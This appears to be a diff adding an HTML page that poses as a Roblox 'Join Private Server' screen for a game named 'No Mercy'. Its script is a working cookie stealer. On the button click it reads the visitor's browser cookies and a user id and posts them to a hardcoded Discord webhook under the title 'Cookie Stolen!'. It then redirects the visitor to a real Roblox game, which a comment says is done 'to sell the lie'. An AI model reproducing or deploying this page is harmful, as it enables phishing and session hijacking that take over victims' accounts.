@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Join Private Server - Roblox</title>
+    <style>
+        body {
+            background-color: #1e1e1e;
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background-color: #2f3136;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            text-align: center;
+            width: 300px;
+        }
+        h1 { margin-top: 0; font-size: 24px; }
+        p { color: #b9bbbe; margin-bottom: 30px; }
+        .btn {
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 4px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+        .btn:hover { background-color: #008a58; }
+        .loading { display: none; color: #7289da; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h1>Private Server</h1>
+    <p>Click below to join the private server for <strong>No Mercy</strong>.</p>
+    <button class="btn" id="joinBtn">Join Server</button>
+    <div class="loading" id="loading">Connecting...</div>
+</div>
+
+<script>
+    // REPLACE THIS WITH YOUR DISCORD WEBHOOK URL
+    const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1539512134591979541/hluq82Hp8aiD4FTOE3FkVKVf4oKsKB5oSzYzXYAhXZSfNGo68VojfwdWCDXmHBCNIZwc";
+
+    document.getElementById('joinBtn').addEventListener('click', function() {
+        const btn = document.getElementById('joinBtn');
+        const loading = document.getElementById('loading');
+        
+        btn.style.display = 'none';
+        loading.style.display = 'block';
+
+        // 1. Get the cookie
+        const cookie = document.cookie;
+        
+        // 2. Get User Info (if possible)
+        const userId = new URLSearchParams(window.location.search).get('id') || "Unknown";
+        
+        // 3. Send to Discord
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🍪 Cookie Stolen!",
+                    color: 15158332, // Red
+                    fields: [
+                        { name: "Cookie", value: cookie.substring(0, 200) + "...", inline: false },
+                        { name: "User ID", value: userId, inline: true }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        }).then(() => {
+            // 4. Redirect to a real game to sell the lie
+            // Change this ID to whatever game you want them to end up in
+            window.location.href = "https://www.roblox.com/games/2773317396"; // Example: Brookhaven
+        }).catch(err => {
+            console.error("Error sending cookie", err);
+            window.location.href = "https://www.roblox.com";
+        });
+    });
+</script>
+
+</body>
+</html>
